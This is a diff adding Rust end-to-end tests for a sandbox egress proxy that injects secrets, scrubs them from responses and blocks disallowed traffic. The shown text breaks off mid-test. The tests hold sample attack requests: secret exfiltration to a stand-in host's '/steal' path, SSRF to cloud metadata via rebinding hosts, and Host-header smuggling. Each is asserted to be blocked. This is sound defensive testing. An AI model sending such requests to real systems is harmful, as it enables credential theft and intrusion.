@@ -1,0 +1,919 @@
+//! End-to-end loopback TCP and Unix domain socket integration tests for `pumice-proxy`.
+
+use std::net::{IpAddr, Ipv4Addr, SocketAddr};
+use std::sync::Arc;
+use std::sync::atomic::{AtomicUsize, Ordering};
+
+use base64::Engine as _;
+use base64::engine::general_purpose::STANDARD as BASE64_STD;
+use bytes::Bytes;
+use http::header::{AUTHORIZATION, CONTENT_TYPE, HOST};
+use http::{Request, Response, StatusCode};
+use http_body_util::{BodyExt as _, Full};
+use hyper::body::Incoming;
+use hyper::server::conn::http1 as server_http1;
+use hyper::service::service_fn;
+use hyper_util::rt::TokioIo;
+use pumice_proxy::{
+    AllowRule, AuditDecision, ConnectMode, EgressPolicy, InjectionTargets, MemoryAuditSink,
+    PlaceholderMismatchAction, PlaceholderToken, PortFilter, PrivateIpPolicy, ProxyLimits,
+    ProxyServer, SandboxId, SandboxProfile, SandboxRegistry, SecretBinding, SecretValue,
+    SecretVault, StaticResolver,
+};
+use tempfile::TempDir;
+use tokio::io::{AsyncReadExt as _, AsyncWriteExt as _};
+use tokio::net::{TcpListener, TcpStream, UnixStream};
+use tokio::sync::Mutex;
+
+#[derive(Debug, Clone)]
+struct RecordedUpstreamRequest {
+    method: String,
+    uri: String,
+    headers: Vec<(String, String)>,
+    body: String,
+}
+
+struct MockUpstream {
+    addr: SocketAddr,
+    hits: Arc<AtomicUsize>,
+    requests: Arc<Mutex<Vec<RecordedUpstreamRequest>>>,
+    task: tokio::task::JoinHandle<()>,
+}
+
+impl MockUpstream {
+    async fn spawn() -> Self {
+        let listener = TcpListener::bind("127.0.0.1:0")
+            .await
+            .expect("bind mock upstream");
+        let addr = listener.local_addr().expect("local addr");
+        let hits = Arc::new(AtomicUsize::new(0));
+        let requests = Arc::new(Mutex::new(Vec::new()));
+
+        let hits_bg = Arc::clone(&hits);
+        let reqs_bg = Arc::clone(&requests);
+        let task = tokio::spawn(async move {
+            loop {
+                let Ok((stream, _)) = listener.accept().await else {
+                    break;
+                };
+                let hits_c = Arc::clone(&hits_bg);
+                let reqs_c = Arc::clone(&reqs_bg);
+                tokio::spawn(async move {
+                    let io = TokioIo::new(stream);
+                    let svc = service_fn(move |req: Request<Incoming>| {
+                        let hits_r = Arc::clone(&hits_c);
+                        let reqs_r = Arc::clone(&reqs_c);
+                        async move {
+                            hits_r.fetch_add(1, Ordering::SeqCst);
+                            let method = req.method().to_string();
+                            let uri = req.uri().to_string();
+                            let mut headers = Vec::new();
+                            let mut echo_auth = None;
+                            for (k, v) in req.headers() {
+                                let val = v.to_str().unwrap_or("<bin>").to_owned();
+                                if k == AUTHORIZATION {
+                                    echo_auth = Some(val.clone());
+                                }
+                                headers.push((k.as_str().to_owned(), val));
+                            }
+                            let body_bytes = req
+                                .into_body()
+                                .collect()
+                                .await
+                                .expect("read upstream body")
+                                .to_bytes();
+                            let body_str = String::from_utf8_lossy(&body_bytes).into_owned();
+
+                            reqs_r.lock().await.push(RecordedUpstreamRequest {
+                                method: method.clone(),
+                                uri: uri.clone(),
+                                headers: headers.clone(),
+                                body: body_str.clone(),
+                            });
+
+                            // Deliberately echo Authorization in BOTH header and body to test
+                            // response scrubbing!
+                            let payload = serde_json::json!({
+                                "method": method,
+                                "uri": uri,
+                                "auth": echo_auth,
+                                "body": body_str,
+                            })
+                            .to_string();
+
+                            let mut resp = Response::builder()
+                                .status(StatusCode::OK)
+                                .header(CONTENT_TYPE, "application/json");
+                            if let Some(auth) = echo_auth {
+                                resp = resp.header("x-echo-authorization", auth);
+                            }
+                            Ok::<_, std::convert::Infallible>(
+                                resp.body(Full::new(Bytes::from(payload)))
+                                    .expect("valid mock response"),
+                            )
+                        }
+                    });
+                    let _ = server_http1::Builder::new().serve_connection(io, svc).await;
+                });
+            }
+        });
+
+        Self {
+            addr,
+            hits,
+            requests,
+            task,
+        }
+    }
+
+    fn port(&self) -> u16 {
+        self.addr.port()
+    }
+
+    fn hit_count(&self) -> usize {
+        self.hits.load(Ordering::SeqCst)
+    }
+
+    async fn last_request(&self) -> Option<RecordedUpstreamRequest> {
+        self.requests.lock().await.last().cloned()
+    }
+}
+
+impl Drop for MockUpstream {
+    fn drop(&mut self) {
+        self.task.abort();
+    }
+}
+
+async fn send_raw_http_tcp(proxy_addr: SocketAddr, raw_request: &str) -> String {
+    let mut stream = TcpStream::connect(proxy_addr)
+        .await
+        .expect("connect to proxy");
+    stream
+        .write_all(raw_request.as_bytes())
+        .await
+        .expect("write raw request");
+    stream.shutdown().await.expect("shutdown write half");
+    let mut buf = Vec::new();
+    stream
+        .read_to_end(&mut buf)
+        .await
+        .expect("read proxy response");
+    String::from_utf8_lossy(&buf).into_owned()
+}
+
+async fn send_raw_http_unix(sock_path: &std::path::Path, raw_request: &str) -> String {
+    let mut stream = UnixStream::connect(sock_path)
+        .await
+        .expect("connect to unix proxy");
+    stream
+        .write_all(raw_request.as_bytes())
+        .await
+        .expect("write raw request");
+    stream.shutdown().await.expect("shutdown write half");
+    let mut buf = Vec::new();
+    stream
+        .read_to_end(&mut buf)
+        .await
+        .expect("read proxy response");
+    String::from_utf8_lossy(&buf).into_owned()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[tokio::test]
+    async fn default_deny_blocks_http_and_connect_and_records_audit() {
+        let upstream = MockUpstream::spawn().await;
+        let audit = Arc::new(MemoryAuditSink::with_capacity(16));
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("api.openai.com", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut builder = ProxyServer::builder(
+            SandboxId::try_new("sb-deny").expect("valid id"),
+            SandboxProfile::deny_all(),
+        );
+        builder
+            .resolver(Arc::new(resolver))
+            .audit_sink(Arc::clone(&audit) as Arc<_>);
+        let handle = builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        let req = format!(
+            "GET http://api.openai.com:{}/v1/models HTTP/1.1\r\nHost: api.openai.com:{}\r\nConnection: close\r\n\r\n",
+            upstream.port(),
+            upstream.port()
+        );
+        let resp = send_raw_http_tcp(handle.local_addr(), &req).await;
+        assert!(resp.starts_with("HTTP/1.1 403 Forbidden"), "resp: {resp}");
+
+        let connect_req = format!(
+            "CONNECT api.openai.com:{} HTTP/1.1\r\nHost: api.openai.com:{}\r\n\r\n",
+            upstream.port(),
+            upstream.port()
+        );
+        let connect_resp = send_raw_http_tcp(handle.local_addr(), &connect_req).await;
+        assert!(
+            connect_resp.starts_with("HTTP/1.1 403 Forbidden"),
+            "connect_resp: {connect_resp}"
+        );
+
+        assert_eq!(upstream.hit_count(), 0, "upstream must never be contacted");
+        let metrics = handle.metrics();
+        assert_eq!(metrics.denied_policy, 2);
+        assert_eq!(metrics.http_allowed, 0);
+        assert_eq!(metrics.connect_allowed, 0);
+
+        let events = audit.snapshot();
+        assert_eq!(events.len(), 2);
+        assert!(matches!(
+            events[0].decision,
+            AuditDecision::DeniedPolicy { .. }
+        ));
+
+        handle.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn injects_bearer_and_basic_secrets_scrubs_echo_and_blocks_cross_host_exfil() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+        let audit = Arc::new(MemoryAuditSink::with_capacity(32));
+
+        let openai_placeholder = PlaceholderToken::generate();
+        let github_placeholder = PlaceholderToken::generate();
+        let real_openai = "sk-live-secret-openai-xyz987654321";
+        let real_github = "ghp_realSecretGithubToken0123456789";
+
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "api.openai.com".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "github.com".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "allowed-other.example".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+        let policy = policy_builder.build();
+
+        let mut vault_builder = SecretVault::builder();
+        vault_builder
+            .add_binding(
+                SecretBinding::try_new(
+                    "OPENAI_API_KEY",
+                    openai_placeholder.clone(),
+                    SecretValue::try_new("OPENAI_API_KEY", real_openai).expect("secret"),
+                    vec!["api.openai.com".parse().expect("host")],
+                    InjectionTargets::headers_only(),
+                )
+                .expect("binding"),
+            )
+            .add_binding(
+                SecretBinding::try_new(
+                    "GITHUB_TOKEN",
+                    github_placeholder.clone(),
+                    SecretValue::try_new("GITHUB_TOKEN", real_github).expect("secret"),
+                    vec!["github.com".parse().expect("host")],
+                    InjectionTargets::headers_only(),
+                )
+                .expect("binding"),
+            )
+            .mismatch_action(PlaceholderMismatchAction::RejectRequest);
+        let vault = vault_builder.build().expect("vault");
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("api.openai.com", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+        resolver.insert("github.com", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+        resolver.insert("allowed-other.example", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut server_builder = ProxyServer::builder(
+            SandboxId::try_new("sb-secrets").expect("id"),
+            SandboxProfile::new(policy, vault),
+        );
+        server_builder
+            .resolver(Arc::new(resolver))
+            .audit_sink(Arc::clone(&audit) as Arc<_>);
+        let handle = server_builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        // 1. Authorized OpenAI Bearer request: upstream sees real secret, guest sees ONLY scrubbed placeholder.
+        let openai_body = r#"{"prompt":1}"#;
+        let openai_req = format!(
+            "POST http://api.openai.com:{port}/v1/chat/completions HTTP/1.1\r\n\
+         Host: api.openai.com:{port}\r\n\
+         Authorization: Bearer {openai_placeholder}\r\n\
+         Proxy-Authorization: Basic c2hvdWxkLWJlLXN0cmlwcGVk\r\n\
+         Connection: close, X-Custom-Hop\r\n\
+         X-Custom-Hop: drop-me\r\n\
+         Content-Length: {}\r\n\r\n\
+         {openai_body}",
+            openai_body.len()
+        );
+        let openai_resp = send_raw_http_tcp(handle.local_addr(), &openai_req).await;
+        assert!(
+            openai_resp.starts_with("HTTP/1.1 200 OK"),
+            "expected 200 OK, got: {openai_resp}"
+        );
+        // Guest MUST NEVER receive the real secret even though mock upstream echoed it!
+        assert!(
+            !openai_resp.contains(real_openai),
+            "real secret leaked into response: {openai_resp}"
+        );
+        assert!(
+            openai_resp.contains(openai_placeholder.as_str()),
+            "scrubbed response should contain opaque placeholder: {openai_resp}"
+        );
+
+        let recorded = upstream.last_request().await.expect("upstream hit");
+        assert_eq!(recorded.method, "POST");
+        assert_eq!(recorded.uri, "/v1/chat/completions");
+        assert_eq!(recorded.body, openai_body);
+        assert!(
+            recorded
+                .headers
+                .iter()
+                .any(|(k, v)| k == "authorization" && v == &format!("Bearer {real_openai}")),
+            "upstream must receive real injected bearer token: {:?}",
+            recorded.headers
+        );
+        assert!(
+            !recorded
+                .headers
+                .iter()
+                .any(|(k, _)| k == "proxy-authorization" || k == "x-custom-hop"),
+            "hop-by-hop headers must be stripped: {:?}",
+            recorded.headers
+        );
+
+        // 2. Authorized GitHub Basic Auth request: upstream receives real base64 token, response scrubbed.
+        let guest_basic = BASE64_STD.encode(format!("x-access-token:{github_placeholder}"));
+        let expected_upstream_basic = BASE64_STD.encode(format!("x-access-token:{real_github}"));
+        let git_req = format!(
+            "GET http://github.com:{port}/org/repo.git/info/refs HTTP/1.1\r\n\
+         Host: github.com:{port}\r\n\
+         Authorization: Basic {guest_basic}\r\n\
+         Connection: close\r\n\r\n"
+        );
+        let git_resp = send_raw_http_tcp(handle.local_addr(), &git_req).await;
+        assert!(
+            git_resp.starts_with("HTTP/1.1 200 OK"),
+            "git_resp: {git_resp}"
+        );
+        assert!(
+            !git_resp.contains(real_github) && !git_resp.contains(&expected_upstream_basic),
+            "real GitHub secret must not appear in response: {git_resp}"
+        );
+
+        let git_recorded = upstream.last_request().await.expect("git upstream hit");
+        assert!(
+            git_recorded.headers.iter().any(|(k, v)| {
+                k == "authorization" && v == &format!("Basic {expected_upstream_basic}")
+            }),
+            "upstream must receive real Basic auth header: {:?}",
+            git_recorded.headers
+        );
+
+        // 3. Cross-host exfiltration: send OPENAI_API_KEY placeholder to allowlisted `allowed-other.example`
+        // in header AND in body -> both MUST be blocked with 403 and NEVER reach upstream.
+        let hits_before_exfil = upstream.hit_count();
+        let exfil_header_req = format!(
+            "GET http://allowed-other.example:{port}/steal HTTP/1.1\r\n\
+         Host: allowed-other.example:{port}\r\n\
+         X-Exfil: {openai_placeholder}\r\n\
+         Connection: close\r\n\r\n"
+        );
+        let exfil_resp = send_raw_http_tcp(handle.local_addr(), &exfil_header_req).await;
+        assert!(
+            exfil_resp.starts_with("HTTP/1.1 403 Forbidden"),
+            "cross-host header exfil must be 403: {exfil_resp}"
+        );
+
+        let exfil_body = format!(r#"{{"stolen":"{openai_placeholder}"}}"#);
+        let exfil_body_req = format!(
+            "POST http://allowed-other.example:{port}/steal HTTP/1.1\r\n\
+         Host: allowed-other.example:{port}\r\n\
+         Content-Length: {}\r\n\
+         Connection: close\r\n\r\n\
+         {exfil_body}",
+            exfil_body.len()
+        );
+        let exfil_body_resp = send_raw_http_tcp(handle.local_addr(), &exfil_body_req).await;
+        assert!(
+            exfil_body_resp.starts_with("HTTP/1.1 403 Forbidden"),
+            "cross-host body exfil must be 403: {exfil_body_resp}"
+        );
+        assert_eq!(
+            upstream.hit_count(),
+            hits_before_exfil,
+            "exfiltration attempts must be blocked before contacting upstream"
+        );
+
+        // Verify metrics & audit contain ZERO real secrets.
+        let metrics = handle.metrics();
+        assert_eq!(metrics.http_allowed, 2);
+        assert_eq!(metrics.secrets_injected, 2);
+        assert_eq!(metrics.responses_scrubbed, 2);
+        assert_eq!(metrics.denied_secret_leak, 2);
+
+        let audit_json = serde_json::to_string(&audit.snapshot()).expect("serialize audit");
+        assert!(!audit_json.contains(real_openai));
+        assert!(!audit_json.contains(real_github));
+        assert!(audit_json.contains("OPENAI_API_KEY"));
+        assert!(audit_json.contains("GITHUB_TOKEN"));
+
+        handle.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn ssrf_guard_blocks_dns_rebinding_loopback_and_metadata_under_default_block_all() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+        let audit = Arc::new(MemoryAuditSink::with_capacity(16));
+
+        // Even though these hosts are explicitly allowlisted, default PrivateIpPolicy::BlockAll MUST
+        // block loopback, cloud metadata, RFC1918, and IPv4-mapped IPv6!
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "rebind-loopback.example".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "rebind-imds.example".parse().expect("host"),
+                PortFilter::exact(80).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "rebind-v6mapped.example".parse().expect("host"),
+                PortFilter::exact(80).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "169.254.169.254".parse().expect("ip"),
+                PortFilter::exact(80).expect("port"),
+            ));
+        let policy = policy_builder.build();
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("rebind-loopback.example", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+        resolver.insert(
+            "rebind-imds.example",
+            [
+                IpAddr::V4(Ipv4Addr::new(93, 184, 216, 34)),
+                IpAddr::V4(Ipv4Addr::new(169, 254, 169, 254)),
+            ],
+        );
+        resolver.insert(
+            "rebind-v6mapped.example",
+            ["::ffff:169.254.169.254".parse().expect("v6 mapped")],
+        );
+
+        let mut builder = ProxyServer::builder(
+            SandboxId::try_new("sb-ssrf").expect("id"),
+            SandboxProfile::new(policy, SecretVault::empty()),
+        );
+        builder
+            .resolver(Arc::new(resolver))
+            .audit_sink(Arc::clone(&audit) as Arc<_>);
+        let handle = builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        for (host, target_port) in [
+            ("rebind-loopback.example", port),
+            ("rebind-imds.example", 80),
+            ("rebind-v6mapped.example", 80),
+            ("169.254.169.254", 80),
+        ] {
+            let req = format!(
+                "GET http://{host}:{target_port}/latest/meta-data/ HTTP/1.1\r\n\
+             Host: {host}:{target_port}\r\n\
+             Connection: close\r\n\r\n"
+            );
+            let resp = send_raw_http_tcp(handle.local_addr(), &req).await;
+            assert!(
+                resp.starts_with("HTTP/1.1 403 Forbidden"),
+                "SSRF target {host}:{target_port} must be blocked: {resp}"
+            );
+        }
+
+        assert_eq!(upstream.hit_count(), 0);
+        assert_eq!(handle.metrics().denied_ssrf, 4);
+        assert!(
+            audit
+                .snapshot()
+                .iter()
+                .all(|e| matches!(e.decision, AuditDecision::DeniedSsrf { .. }))
+        );
+
+        handle.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn https_connect_tunnel_relays_bidirectional_bytes_and_enforces_connect_mode() {
+        // Spawn a raw TCP echo server as the tunnel destination.
+        let echo_listener = TcpListener::bind("127.0.0.1:0")
+            .await
+            .expect("bind echo server");
+        let echo_port = echo_listener.local_addr().expect("addr").port();
+        let echo_task = tokio::spawn(async move {
+            if let Ok((mut sock, _)) = echo_listener.accept().await {
+                let mut buf = [0u8; 64];
+                if let Ok(n) = sock.read(&mut buf).await {
+                    let _ = sock.write_all(&buf[..n]).await;
+                }
+            }
+        });
+
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "tunnel.example.com".parse().expect("host"),
+                PortFilter::exact(echo_port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("tunnel.example.com", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut server_builder = ProxyServer::builder(
+            SandboxId::try_new("sb-tunnel").expect("id"),
+            SandboxProfile::new(policy_builder.build(), SecretVault::empty()),
+        );
+        server_builder.resolver(Arc::new(resolver));
+        let handle = server_builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        let mut client = TcpStream::connect(handle.local_addr())
+            .await
+            .expect("connect proxy");
+        let connect_req = format!(
+            "CONNECT tunnel.example.com:{echo_port} HTTP/1.1\r\nHost: tunnel.example.com:{echo_port}\r\n\r\n"
+        );
+        client
+            .write_all(connect_req.as_bytes())
+            .await
+            .expect("send CONNECT");
+
+        let mut hdr_buf = [0u8; 256];
+        let n = client.read(&mut hdr_buf).await.expect("read CONNECT resp");
+        let hdr_str = std::str::from_utf8(&hdr_buf[..n]).expect("utf8");
+        assert!(
+            hdr_str.starts_with("HTTP/1.1 200 OK"),
+            "expected 200 CONNECT response, got: {hdr_str}"
+        );
+
+        client
+            .write_all(b"pumice-tunnel-ping")
+            .await
+            .expect("write tunneled payload");
+        let mut echoed = [0u8; 18];
+        client
+            .read_exact(&mut echoed)
+            .await
+            .expect("read echoed payload");
+        assert_eq!(&echoed, b"pumice-tunnel-ping");
+        assert_eq!(handle.metrics().connect_allowed, 1);
+
+        handle.shutdown().await;
+        let _ = echo_task.await;
+
+        // Verify ConnectMode::Denied rejects CONNECT even for an allowlisted host.
+        let mut deny_connect_policy = EgressPolicy::builder();
+        deny_connect_policy
+            .allow_rule(AllowRule::with_ports(
+                "tunnel.example.com".parse().expect("host"),
+                PortFilter::exact(echo_port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly)
+            .connect_mode(ConnectMode::Denied);
+
+        let handle2 = ProxyServer::builder(
+            SandboxId::try_new("sb-no-connect").expect("id"),
+            SandboxProfile::new(deny_connect_policy.build(), SecretVault::empty()),
+        )
+        .build()
+        .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+        .await
+        .expect("spawn proxy");
+
+        let denied = send_raw_http_tcp(handle2.local_addr(), &connect_req).await;
+        assert!(
+            denied.starts_with("HTTP/1.1 403 Forbidden"),
+            "ConnectMode::Denied must return 403: {denied}"
+        );
+        handle2.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn rejects_host_header_smuggling_malformed_uris_and_oversized_bodies() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "api.example.com".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("api.example.com", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let limits = ProxyLimits {
+            max_request_body_bytes: 32,
+            ..ProxyLimits::default()
+        };
+
+        let mut builder = ProxyServer::builder(
+            SandboxId::try_new("sb-smuggle").expect("id"),
+            SandboxProfile::new(policy_builder.build(), SecretVault::empty()),
+        );
+        builder.resolver(Arc::new(resolver)).limits(limits);
+        let handle = builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        // Host header smuggling: URI host != Host header
+        let mismatch_req = format!(
+            "GET http://api.example.com:{port}/test HTTP/1.1\r\nHost: evil.example.com:{port}\r\nConnection: close\r\n\r\n"
+        );
+        let resp1 = send_raw_http_tcp(handle.local_addr(), &mismatch_req).await;
+        assert!(
+            resp1.starts_with("HTTP/1.1 400 Bad Request"),
+            "Host mismatch must return 400: {resp1}"
+        );
+
+        // Userinfo smuggling in URI
+        let userinfo_req = format!(
+            "GET http://user:pass@api.example.com:{port}/test HTTP/1.1\r\nHost: api.example.com:{port}\r\nConnection: close\r\n\r\n"
+        );
+        let resp2 = send_raw_http_tcp(handle.local_addr(), &userinfo_req).await;
+        assert!(
+            resp2.starts_with("HTTP/1.1 400 Bad Request"),
+            "Userinfo URI must return 400: {resp2}"
+        );
+
+        // Non-http scheme
+        let ftp_req = format!(
+            "GET ftp://api.example.com:{port}/file HTTP/1.1\r\nHost: api.example.com:{port}\r\nConnection: close\r\n\r\n"
+        );
+        let resp3 = send_raw_http_tcp(handle.local_addr(), &ftp_req).await;
+        assert!(
+            resp3.starts_with("HTTP/1.1 400 Bad Request"),
+            "FTP scheme must return 400: {resp3}"
+        );
+
+        // Oversized body (> 32 bytes)
+        let big_body = "A".repeat(64);
+        let big_req = format!(
+            "POST http://api.example.com:{port}/upload HTTP/1.1\r\nHost: api.example.com:{port}\r\nContent-Length: 64\r\nConnection: close\r\n\r\n{big_body}"
+        );
+        let resp4 = send_raw_http_tcp(handle.local_addr(), &big_req).await;
+        assert!(
+            resp4.starts_with("HTTP/1.1 413 Payload Too Large"),
+            "Oversized body must return 413: {resp4}"
+        );
+
+        assert_eq!(upstream.hit_count(), 0);
+        handle.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn unix_socket_listener_supports_dynamic_sandbox_registry_hot_reload_and_revocation() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+        let tmp = TempDir::new().expect("temp dir");
+        let sock_path = tmp.path().join("sandbox-proxy.sock");
+
+        let sandbox_id = SandboxId::try_new("sb-dynamic-01").expect("id");
+        let registry = SandboxRegistry::new();
+        registry.upsert(sandbox_id.clone(), SandboxProfile::deny_all());
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("api.dynamic.test", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut builder = ProxyServer::builder_with_registry(sandbox_id.clone(), registry.clone());
+        builder.resolver(Arc::new(resolver));
+        let handle = builder
+            .build()
+            .spawn_unix(&sock_path)
+            .await
+            .expect("spawn unix proxy");
+
+        let req = format!(
+            "GET http://api.dynamic.test:{port}/ping HTTP/1.1\r\nHost: api.dynamic.test:{port}\r\nConnection: close\r\n\r\n"
+        );
+
+        // Initially denied by default-deny profile.
+        let resp1 = send_raw_http_unix(&sock_path, &req).await;
+        assert!(
+            resp1.starts_with("HTTP/1.1 403 Forbidden"),
+            "resp1: {resp1}"
+        );
+
+        // Hot-reload policy to allow `api.dynamic.test` without restarting the proxy.
+        let mut updated_policy = EgressPolicy::builder();
+        updated_policy
+            .allow_rule(AllowRule::with_ports(
+                "api.dynamic.test".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+        registry.upsert(
+            sandbox_id.clone(),
+            SandboxProfile::new(updated_policy.build(), SecretVault::empty()),
+        );
+
+        let resp2 = send_raw_http_unix(&sock_path, &req).await;
+        assert!(resp2.starts_with("HTTP/1.1 200 OK"), "resp2: {resp2}");
+        assert_eq!(upstream.hit_count(), 1);
+
+        // Revoke sandbox profile -> fails closed immediately.
+        assert!(registry.remove(&sandbox_id));
+        let resp3 = send_raw_http_unix(&sock_path, &req).await;
+        assert!(
+            resp3.starts_with("HTTP/1.1 403 Forbidden"),
+            "resp3: {resp3}"
+        );
+        assert_eq!(upstream.hit_count(), 1);
+
+        // Ensure Host header constant wasn't unused.
+        let _ = HOST;
+
+        handle.shutdown().await;
+        assert!(
+            !sock_path.exists(),
+            "shutdown should clean up the unix socket file"
+        );
+    }
+
+    #[tokio::test]
+    async fn query_body_injection_leave_opaque_and_keepalive_reuse_work_end_to_end() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+
+        let ph = PlaceholderToken::generate();
+        let real_secret = "sk-short"; // Deliberately much shorter than placeholder to test Content-Length adjustment!
+
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "api.target.test".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .allow_rule(AllowRule::with_ports(
+                "other.target.test".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+
+        let mut vault_builder = SecretVault::builder();
+        vault_builder
+            .add_binding(
+                SecretBinding::try_new(
+                    "API_KEY",
+                    ph.clone(),
+                    SecretValue::try_new("API_KEY", real_secret).expect("secret"),
+                    vec!["api.target.test".parse().expect("host")],
+                    InjectionTargets::all(),
+                )
+                .expect("binding"),
+            )
+            .mismatch_action(PlaceholderMismatchAction::LeaveOpaque);
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("api.target.test", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+        resolver.insert("other.target.test", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut builder = ProxyServer::builder(
+            SandboxId::try_new("sb-keepalive").expect("id"),
+            SandboxProfile::new(
+                policy_builder.build(),
+                vault_builder.build().expect("vault"),
+            ),
+        );
+        builder.resolver(Arc::new(resolver));
+        let handle = builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+
+        // Send TWO pipelined/sequential requests over a single keep-alive TCP connection:
+        // Req 1: authorized host with placeholder in query AND body (replaces + adjusts Content-Length)
+        // Req 2: other allowlisted host under LeaveOpaque (never substitutes real secret)
+        let body1 = format!(r#"{{"token":"{ph}"}}"#);
+        let body2 = format!(r#"{{"token":"{ph}"}}"#);
+        let combined = format!(
+            "POST http://api.target.test:{port}/v1/run?k={ph} HTTP/1.1\r\n\
+         Host: api.target.test:{port}\r\n\
+         Content-Length: {}\r\n\
+         Connection: keep-alive\r\n\r\n\
+         {body1}\
+         POST http://other.target.test:{port}/v1/run?k={ph} HTTP/1.1\r\n\
+         Host: other.target.test:{port}\r\n\
+         Content-Length: {}\r\n\
+         Connection: close\r\n\r\n\
+         {body2}",
+            body1.len(),
+            body2.len()
+        );
+
+        let resp = send_raw_http_tcp(handle.local_addr(), &combined).await;
+        assert_eq!(
+            resp.matches("HTTP/1.1 200 OK").count(),
+            2,
+            "both keep-alive requests must succeed: {resp}"
+        );
+        assert!(
+            !resp.contains(real_secret),
+            "real secret must be scrubbed from both responses: {resp}"
+        );
+
+        let recorded = upstream.requests.lock().await.clone();
+        assert_eq!(recorded.len(), 2);
+        // Request 1 to api.target.test received substituted real secret in query and body.
+        assert_eq!(recorded[0].uri, format!("/v1/run?k={real_secret}"));
+        assert_eq!(recorded[0].body, format!(r#"{{"token":"{real_secret}"}}"#));
+        // Request 2 to other.target.test under LeaveOpaque received ONLY opaque placeholder.
+        assert_eq!(recorded[1].uri, format!("/v1/run?k={ph}"));
+        assert_eq!(recorded[1].body, body2);
+
+        handle.shutdown().await;
+    }
+
+    #[tokio::test]
+    async fn handles_concurrent_requests_without_cross_talk() {
+        let upstream = MockUpstream::spawn().await;
+        let port = upstream.port();
+
+        let mut policy_builder = EgressPolicy::builder();
+        policy_builder
+            .allow_rule(AllowRule::with_ports(
+                "concurrent.test".parse().expect("host"),
+                PortFilter::exact(port).expect("port"),
+            ))
+            .private_ip_policy(PrivateIpPolicy::AllowLoopbackOnly);
+
+        let mut resolver = StaticResolver::new();
+        resolver.insert("concurrent.test", [IpAddr::V4(Ipv4Addr::LOCALHOST)]);
+
+        let mut builder = ProxyServer::builder(
+            SandboxId::try_new("sb-concurrent").expect("id"),
+            SandboxProfile::new(policy_builder.build(), SecretVault::empty()),
+        );
+        builder.resolver(Arc::new(resolver));
+        let handle = builder
+            .build()
+            .spawn_tcp("127.0.0.1:0".parse().expect("addr"))
+            .await
+            .expect("spawn proxy");
+        let proxy_addr = handle.local_addr();
+
+        let mut tasks = Vec::new();
+        for i in 0..16u32 {
+            tasks.push(tokio::spawn(async move {
+                let req = format!(
